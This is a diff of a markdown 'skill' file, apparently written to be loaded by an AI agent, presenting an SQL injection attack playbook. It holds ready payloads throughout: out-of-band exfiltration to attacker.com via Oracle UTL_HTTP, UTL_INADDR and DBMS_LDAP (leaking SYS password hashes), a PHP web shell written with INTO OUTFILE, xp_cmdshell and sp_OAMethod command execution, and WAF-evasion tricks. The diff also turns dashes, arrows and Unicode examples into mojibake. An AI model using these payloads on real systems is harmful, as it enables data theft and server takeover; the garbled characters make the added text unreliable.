@@ -1,16 +1,17 @@
----
+﻿---
 name: sqli-sql-injection
+cwe: [CWE-89]
 description: >-
   SQL injection playbook. Use when input reaches SQL queries, authentication logic, sorting, filtering, reporting, or DB-specific blind and out-of-band execution paths.
 ---
 
-# SKILL: SQL Injection — Expert Attack Playbook
+# SKILL: SQL Injection â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Advanced SQLi techniques. Assumes basic UNION/error/boolean-blind fundamentals known. Focuses on: per-database exploitation, out-of-band exfiltration, second-order injection, parameterized query bypass scenarios, filter evasion, and escalation to OS. For real-world CVE cases, SMB/DNS OOB exfiltration, INSERT/UPDATE injection patterns, and framework-specific exploitation (ThinkPHP, Django GIS), load the companion [SCENARIOS.md](./SCENARIOS.md).
 
 ## 0. RELATED ROUTING
 
-- [ghost-bits-cast-attack](../ghost-bits-cast-attack/SKILL.md) when the backend is **Java with Jackson** and your SQL keywords are WAF-blocked — Jackson's `charToHex` table is indexed by `ch & 0xFF`, so a Unicode character like `丰` (U+4E30) resolves to hex digit `0` inside a `\uXXXX` escape sequence, letting you smuggle `UNION`, `SELECT`, `1`, etc. without the WAF ever seeing them
+- [ghost-bits-cast-attack](../ghost-bits-cast-attack/SKILL.md) when the backend is **Java with Jackson** and your SQL keywords are WAF-blocked â€” Jackson's `charToHex` table is indexed by `ch & 0xFF`, so a Unicode character like `ä¸°` (U+4E30) resolves to hex digit `0` inside a `\uXXXX` escape sequence, letting you smuggle `UNION`, `SELECT`, `1`, etc. without the WAF ever seeing them
 
 ## 1. QUICK START
 
@@ -75,7 +76,7 @@ If you have only confirmed a suspicious SQL sink, do not load extra payload skil
 
 ---
 
-## 1. DETECTION — SUBTLE INDICATORS
+## 1. DETECTION â€” SUBTLE INDICATORS
 
 Most SQLi is found by **behavioral differences**, not errors:
 
@@ -89,7 +90,7 @@ Most SQLi is found by **behavioral differences**, not errors:
 | 500 error on `'`, 200 on `''` | Unhandled exception = SQLi |
 | Different HTTP response size | Boolean blind indicator |
 
-**Critical**: test in ALL parameter types — URL query, POST body, JSON fields, XML values, HTTP headers (X-Forwarded-For, User-Agent, Referer, Cookie values).
+**Critical**: test in ALL parameter types â€” URL query, POST body, JSON fields, XML values, HTTP headers (X-Forwarded-For, User-Agent, Referer, Cookie values).
 
 ---
 
@@ -127,13 +128,13 @@ current_user           -- current user
 ```sql
 ORDER BY 1--
 ORDER BY 2--
-ORDER BY N--   ← until error = N-1 columns
+ORDER BY N--   â† until error = N-1 columns
 ```
 
 **Column type detection** (NULL is safest):
 ```sql
 UNION SELECT NULL,NULL,NULL--
-UNION SELECT 'a',NULL,NULL--  ← find string column
+UNION SELECT 'a',NULL,NULL--  â† find string column
 ```
 
 **Database-specific string concat** (required when column accepts only int):
@@ -153,7 +154,7 @@ username||':'||password
 
 ---
 
-## 4. BLIND INJECTION — INFERENCE TECHNIQUES
+## 4. BLIND INJECTION â€” INFERENCE TECHNIQUES
 
 ### Boolean Blind (conditional response difference)
 ```sql
@@ -187,11 +188,11 @@ username||':'||password
 
 ---
 
-## 5. OUT-OF-BAND (OOB) EXFILTRATION — CRITICAL
+## 5. OUT-OF-BAND (OOB) EXFILTRATION â€” CRITICAL
 
 Use when blind injection has no time/boolean indicator, or when batch queries can't return data inline.
 
-### MSSQL — OpenRowSet (requires SQLOLEDB, outbound TCP)
+### MSSQL â€” OpenRowSet (requires SQLOLEDB, outbound TCP)
 ```sql
 '; INSERT INTO OPENROWSET(
   'SQLOLEDB',
@@ -208,19 +209,19 @@ Use when blind injection has no time/boolean indicator, or when batch queries ca
 ```
 Use **port 80 or 443** to bypass firewall egress restrictions.
 
-### Oracle — UTL_HTTP (HTTP GET with data in URL path)
+### Oracle â€” UTL_HTTP (HTTP GET with data in URL path)
 ```sql
 '+UTL_HTTP.REQUEST('http://attacker.com/'||(SELECT username FROM all_users WHERE ROWNUM=1))--
 ```
-Oracle's UTL_HTTP supports proxy — can exfil through corporate proxy!
+Oracle's UTL_HTTP supports proxy â€” can exfil through corporate proxy!
 
-### Oracle — UTL_INADDR (DNS exfiltration — often bypasses HTTP restrictions)
+### Oracle â€” UTL_INADDR (DNS exfiltration â€” often bypasses HTTP restrictions)
 ```sql
 '+UTL_INADDR.GET_HOST_NAME((SELECT password FROM dba_users WHERE username='SYS')||'.attacker.com')--
 ```
-Attacker sees: `HASH_VALUE.attacker.com` DNS query → read password hash.
+Attacker sees: `HASH_VALUE.attacker.com` DNS query â†’ read password hash.
 
-### Oracle — UTL_SMTP / UTL_TCP
+### Oracle â€” UTL_SMTP / UTL_TCP
 ```sql
 -- Email large data dumps:
 UTL_SMTP.SENDMAIL(...)  -- send query results via email
@@ -229,14 +230,14 @@ UTL_SMTP.SENDMAIL(...)  -- send query results via email
 UTL_TCP.OPEN_CONNECTION('attacker.com', 80)
 ```
 
-### MySQL — DNS via LOAD_FILE (Windows + UNC path)
+### MySQL â€” DNS via LOAD_FILE (Windows + UNC path)
 ```sql
 SELECT LOAD_FILE('\\\\attacker.com\\share')
 -- Triggers DNS lookup before connection attempt
 -- Works on Windows hosts with outbound SMB
 ```
 
-### MySQL — INTO OUTFILE (in-band filesystem write)
+### MySQL â€” INTO OUTFILE (in-band filesystem write)
 ```sql
 SELECT "<?php system($_GET['c']); ?>" INTO OUTFILE '/var/www/html/shell.php'
 -- Requirements: FILE privilege, writable web root, secure_file_priv=''
@@ -244,9 +245,9 @@ SELECT "<?php system($_GET['c']); ?>" INTO OUTFILE '/var/www/html/shell.php'
 
 ---
 
-## 6. ESCALATION — OS COMMAND EXECUTION
+## 6. ESCALATION â€” OS COMMAND EXECUTION
 
-### MSSQL — xp_cmdshell (if enabled, or if sysadmin)
+### MSSQL â€” xp_cmdshell (if enabled, or if sysadmin)
 ```sql
 '; EXEC xp_cmdshell('whoami')--
 
@@ -255,10 +256,10 @@ SELECT "<?php system($_GET['c']); ?>" INTO OUTFILE '/var/www/html/shell.php'
 '; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE--
 ```
 
-### MySQL — UDF (User Defined Functions)
+### MySQL â€” UDF (User Defined Functions)
 Write malicious shared library to filesystem, then `CREATE FUNCTION ... SONAME`.
 
-### Oracle — Java Stored Procedures
+### Oracle â€” Java Stored Procedures
 ```sql
 -- Create Java class:
 EXEC dbms_java.grant_permission('SCOTT','SYS:java.io.FilePermission','<<ALL FILES>>','execute');
@@ -278,7 +279,7 @@ EXEC dbms_java.grant_permission('SCOTT','SYS:java.io.FilePermission','<<ALL FILE
    ```sql
    UPDATE users SET password='newpass' WHERE username='admin'--'
    ```
-4. Comment strips the condition → updates **admin's** password
+4. Comment strips the condition â†’ updates **admin's** password
 
 **Key insight**: Any application function that reads stored data and uses it in a new DB query is a second-order candidate. Review: password change, profile update, admin action on user data.
 
@@ -288,17 +289,17 @@ EXEC dbms_java.grant_permission('SCOTT','SYS:java.io.FilePermission','<<ALL FILE
 
 Parameterized queries do NOT prevent SQLi when:
 
-1. **Table/column names are user-controlled** — params can't parameterize identifiers:
+1. **Table/column names are user-controlled** â€” params can't parameterize identifiers:
    ```sql
    -- UNSAFE even with params:
    "SELECT * FROM " + tableName + " WHERE id = ?"
    ```
    Mitigation: whitelist-validate table/column names.
 
-2. **Partial parameterization** — some fields concatenated, others parameterized:
+2. **Partial parameterization** â€” some fields concatenated, others parameterized:
    ```sql
    "SELECT * FROM users WHERE type='" + userType + "' AND id=?"
-   -- userType not parameterized → injection
+   -- userType not parameterized â†’ injection
    ```
 
 3. **IN clause** with dynamic count (common mistake in ORMs):
@@ -306,7 +307,7 @@ Parameterized queries do NOT prevent SQLi when:
    SELECT * FROM items WHERE id IN (1, 2, ?)  -- only last is parameterized
    ```
 
-4. **Second-order** — data retrieved from DB assumed clean, re-used in query without params.
+4. **Second-order** â€” data retrieved from DB assumed clean, re-used in query without params.
 
 ---
 
@@ -385,21 +386,21 @@ SELECT column_name FROM information_schema.columns WHERE table_name='users'
 
 ## 11. STORED PROCEDURE ABUSE
 
-### MSSQL — sp_OAMethod (COM automation)
+### MSSQL â€” sp_OAMethod (COM automation)
 ```sql
 DECLARE @o INT
 EXEC sp_OACreate 'wscript.shell', @o OUT
 EXEC sp_OAMethod @o, 'run', NULL, 'cmd.exe /c whoami > C:\out.txt'
 ```
 
-### Oracle — DBMS_LDAP (outbound LDAP = DNS exfil)
+### Oracle â€” DBMS_LDAP (outbound LDAP = DNS exfil)
 ```sql
 SELECT DBMS_LDAP.INIT((SELECT password FROM dba_users WHERE username='SYS')||'.attacker.com',389) FROM dual
 ```
 
 ---
 
-## 12. QUICK REFERENCE — INJECTION TEST STRINGS
+## 12. QUICK REFERENCE â€” INJECTION TEST STRINGS
 
 ```
 '                          -- break string context
@@ -409,7 +410,7 @@ SELECT DBMS_LDAP.INIT((SELECT password FROM dba_users WHERE username='SYS')||'.a
 '; SELECT 1--             -- statement termination
 ' UNION SELECT NULL--     -- UNION test
 ' AND 1=1--               -- boolean true
-' AND 1=2--               -- boolean false (different response → injectable)
+' AND 1=2--               -- boolean false (different response â†’ injectable)
 1; WAITFOR DELAY '0:0:3'-- -- MSSQL time delay
 1 AND SLEEP(3)--          -- MySQL time delay
 1 AND 1=dbms_pipe.receive_message(('a'),3)-- -- Oracle time delay
@@ -483,7 +484,7 @@ $pdo->setAttribute(PDO::ATTR_EMULATE_PREPARES, true);
 
 ### Entry Point Detection (Unicode tricks)
 ```
-U+02BA ʺ (modifier letter double prime) → "
-U+02B9 ʹ (modifier letter prime) → '
-%%2727 → %27 → '
+U+02BA Êº (modifier letter double prime) â†’ "
+U+02B9 Ê¹ (modifier letter prime) â†’ '
+%%2727 â†’ %27 â†’ '
 ```
